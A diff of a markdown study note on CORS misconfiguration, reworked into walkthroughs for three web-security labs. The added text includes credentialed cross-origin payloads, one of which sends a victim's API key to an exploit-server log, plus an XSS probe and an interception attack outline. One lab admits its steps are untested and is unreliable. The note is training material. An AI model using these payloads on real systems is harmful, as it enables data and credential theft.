@@ -4,7 +4,18 @@
 
 > **In plain words:** Rules that decide which other websites may read a site's data.
 
-**On this page:** [What it is](#what-it-is) · [Quick test list](#quick-test-list) · [Common mistakes](#common-mistakes) · [Mitigation](#mitigation)
+Browsers keep websites in separate rooms so they can't read each other's letters. CORS is the polite way to open a door between two rooms. Some sites open it for everybody, and that's where we walk in.
+
+**On this page:** [What it is](#what-it-is) · [Impact](#impact) · [Quick test list](#quick-test-list) · [Labs](#labs) · [Internal sites without login](#internal-sites-without-login) · [Mitigation](#mitigation)
+
+<details>
+<summary><b>Jump to a lab (3)</b></summary>
+
+1. [Basic origin reflection](#lab-basic-origin-reflection)
+2. [Trusted null origin](#lab-trusted-null-origin)
+3. [Trusted insecure protocols](#lab-trusted-insecure-protocols)
+
+</details>
 
 ## What it is
 
@@ -20,6 +31,12 @@ CORS does not protect against [CSRF](23-csrf.md).
 | `Access-Control-Allow-Origin` | The site allowed to read the reply |
 | `Access-Control-Allow-Credentials: true` | Cookies may be included |
 
+## Impact
+
+- A malicious site reads the victim's private data, such as API keys.
+- Stolen tokens can lead to account takeover.
+- Internal sites can be read through an employee's browser.
+
 ## Quick test list
 
 Change the `Origin` header to each of these and check whether the reply allows it:
@@ -29,17 +46,15 @@ Change the `Origin` header to each of these and check whether the reply allows i
 3. A name that **starts** with the site's domain
 4. A name that **ends** with the site's domain
 
-## Common mistakes
+## Labs
 
-### 1. Any origin is accepted
+In each lab, the goal is to get the administrator's API key.
 
-The server copies the `Origin` header into its reply:
+### Lab: Basic origin reflection
 
-```http
-GET /sensitive-victim-data HTTP/1.1
-Host: vulnerable-website.com
-Origin: https://malicious-website.com
-```
+**Goal:** Get the administrator's API key.
+
+**Method:** The server copies any `Origin` into its reply, so every site is "trusted":
 
 ```http
 HTTP/1.1 200 OK
@@ -47,11 +62,11 @@ Access-Control-Allow-Origin: https://malicious-website.com
 Access-Control-Allow-Credentials: true
 ```
 
-**Lab: basic origin reflection**
+**Steps**
 
-1. Log in and find the `/accountDetails` request.
+1. Log in and send the `/accountDetails` request to Repeater.
 2. Add an `Origin` header with any domain. The reply allows it.
-3. Put this on the exploit server and deliver it. The victim's API key appears in the log:
+3. Put this on the exploit server and deliver it:
 
 ```html
 <script>
@@ -66,34 +81,48 @@ function reqListener() {
 </script>
 ```
 
-### 2. The `null` origin is allowed
+4. Open the access log, copy the API key and submit it.
 
-Some sites allow `Origin: null`. A sandboxed iframe can send this value, so an attacker can use it.
+### Lab: Trusted null origin
 
-### 3. A trusted site has XSS
+**Goal:** Get the administrator's API key.
 
-If the site trusts a subdomain that has an XSS flaw, the attacker can use that subdomain to read data:
+**Method:** The site allows `Origin: null`. A sandboxed iframe sends exactly that value.
 
-```text
-https://subdomain.vulnerable-website.com/?xss=<script>cors-stuff-here</script>
+*This lab was not in my original notes. The steps come from general knowledge and have not been run again, so check each one as you go.*
+
+**Steps**
+
+1. In Repeater, add `Origin: null` to `/accountDetails`. The reply allows it.
+2. Put this on the exploit server and deliver it:
+
+```html
+<iframe sandbox="allow-scripts allow-top-navigation allow-forms" srcdoc="<script>
+var req = new XMLHttpRequest();
+req.onload = reqListener;
+req.open('get','https://YOUR-LAB-ID.web-security-academy.net/accountDetails',true);
+req.withCredentials = true;
+req.send();
+function reqListener() {
+  location='https://YOUR-EXPLOIT-SERVER.exploit-server.net/log?key='+encodeURIComponent(this.responseText);
+}
+</script>"></iframe>
 ```
 
-#### Trusting an HTTP subdomain
+3. Copy the API key from the log and submit it.
 
-If the trusted subdomain uses plain HTTP, someone who can intercept the victim's traffic can abuse it:
+### Lab: Trusted insecure protocols
 
-1. The victim makes a plain HTTP request.
-2. The attacker redirects it to `http://trusted-subdomain.vulnerable-website.com`.
-3. The attacker intercepts that request and returns a page with a CORS request.
-4. The browser sends the request to the main site from the trusted origin.
-5. The site returns the private data, and the attacker's page reads it.
+**Goal:** Get the administrator's API key.
 
-**Lab steps**
+**Method:** The site trusts all its subdomains, even over plain HTTP. One of them has XSS, so your script runs from a trusted place.
 
-1. Log in and find `/accountDetails`. The `Access-Control-Allow-Credentials` header shows that CORS is supported.
-2. Send an `Origin` that ends with the lab's domain, such as `http://stock.YOUR-LAB-ID.web-security-academy.net`. The reply copies it into `Access-Control-Allow-Origin`.
-3. Click **Check stock**. It opens an HTTP subdomain. Test `productId=<script>alert(1)</script>`. It has XSS.
-4. Combine both flaws on the exploit server:
+**Steps**
+
+1. In Repeater, test `Origin: http://stock.YOUR-LAB-ID.web-security-academy.net`. The reply allows it.
+2. Click **Check stock**. It opens that HTTP subdomain.
+3. Test `productId=<script>alert(1)</script>`. It has XSS.
+4. Put this on the exploit server and deliver it:
 
 ```html
 <script>
@@ -101,9 +130,16 @@ document.location="http://stock.YOUR-LAB-ID.web-security-academy.net/?productId=
 </script>
 ```
 
-5. The administrator's API key appears in the log.
+5. Copy the API key from the log and submit it.
 
-### 4. Internal sites without login
+**In real life** no XSS is needed if someone can intercept the victim's traffic:
+
+1. The victim makes any plain HTTP request.
+2. The attacker redirects it to `http://trusted-subdomain.vulnerable-website.com`.
+3. The attacker answers with a page that contains a CORS request.
+4. The browser sends it to the main site from the trusted origin, and the page reads the reply.
+
+## Internal sites without login
 
 Without `Access-Control-Allow-Credentials: true`, cookies are not sent, so an attacker usually gets only public content. Internal sites are the exception:
 
